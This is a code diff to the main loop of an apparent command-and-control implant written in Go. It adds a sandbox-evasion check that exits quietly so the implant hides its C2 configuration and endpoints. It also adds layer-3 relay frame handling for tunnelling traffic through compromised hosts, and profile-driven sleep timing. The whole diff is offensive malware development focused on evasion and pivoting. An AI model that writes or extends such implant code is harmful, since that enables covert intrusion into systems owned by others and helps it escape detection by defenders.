@@ -38,6 +38,11 @@ func main() {
 		logger.Error("load config failed", "err", err)
 		os.Exit(1)
 	}
+	if err := profilePreFlight(); err != nil {
+		// Ghost environment gate: exit silently as a benign process rather
+		// than revealing the C2 configuration or network endpoints.
+		os.Exit(0)
+	}
 	if cfg.KillDateReached(time.Now()) {
 		logger.Error("kill date reached", "kill_date_unix", cfg.KillDateUnix)
 		os.Exit(1)
@@ -98,7 +103,9 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 			logger.Info("session established", "session_id", c.sessionID, "transport", "ready")
 		}
 
-		bundle, err := buildPollBundle(c, pending, pendingControls, pivots.DrainOutbound(32, 256<<10))
+		outFrames := pivots.DrainOutbound(32, 256<<10)
+		outFrames = append(outFrames, l3Relays.DrainOutbound(32, 256<<10)...)
+		bundle, err := buildPollBundle(c, pending, pendingControls, outFrames)
 		if err != nil {
 			return err
 		}
@@ -141,6 +148,12 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 				}
 				continue
 			}
+			if frame.GetHeader().GetType() == pb.FrameType_FRAME_TYPE_RELAY {
+				if err := l3Relays.HandleFrame(frame); err != nil {
+					logger.Warn("relay frame failed", "err", err)
+				}
+				continue
+			}
 			if frame.GetHeader().GetType() != pb.FrameType_FRAME_TYPE_TASK {
 				continue
 			}
@@ -160,11 +173,11 @@ func run(ctx context.Context, c *implantClient, logger *slog.Logger) error {
 				"error_code", result.GetErrorCode().String())
 		}
 
-		if len(pending) > 0 || len(pendingControls) > 0 || pivots.Active() > 0 || pivots.Pending() {
+		if len(pending) > 0 || len(pendingControls) > 0 || pivots.Active() > 0 || pivots.Pending() || l3Relays.Busy() {
 			if !sleepCtx(ctx, 50*time.Millisecond) {
 				return nil
 			}
-		} else if !sleepCtx(ctx, jitteredSleep(c)) {
+		} else if !profileSleep(ctx, jitteredSleep(c)) {
 			return nil
 		}
 	}
